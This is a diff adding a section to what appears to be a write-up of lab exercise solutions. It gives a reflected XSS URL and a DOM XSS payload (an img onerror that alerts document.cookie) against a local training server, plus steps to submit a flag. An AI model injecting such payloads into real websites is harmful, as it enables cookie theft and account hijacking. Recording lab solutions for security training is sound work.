@@ -48,3 +48,13 @@
 #Open http://192.168.100.111/reflected/?name=<script>alert%28document.cookie%29<%2Fscript> in the browser
 #Should work lul
 ```
+
+## 11.5
+```bash
+#Open http://192.168.100.111/dom/ in the browser
+#Enter the following payload in the favourite music field:
+<img src="nonexistenterror" onerror="alert(document.cookie)">
+#Click Poll! (an alert displaying the test cookie appears)
+#Click OK
+#If the task does not complete automatically, open http://192.168.100.11/status and submit the flag on the platform
+```
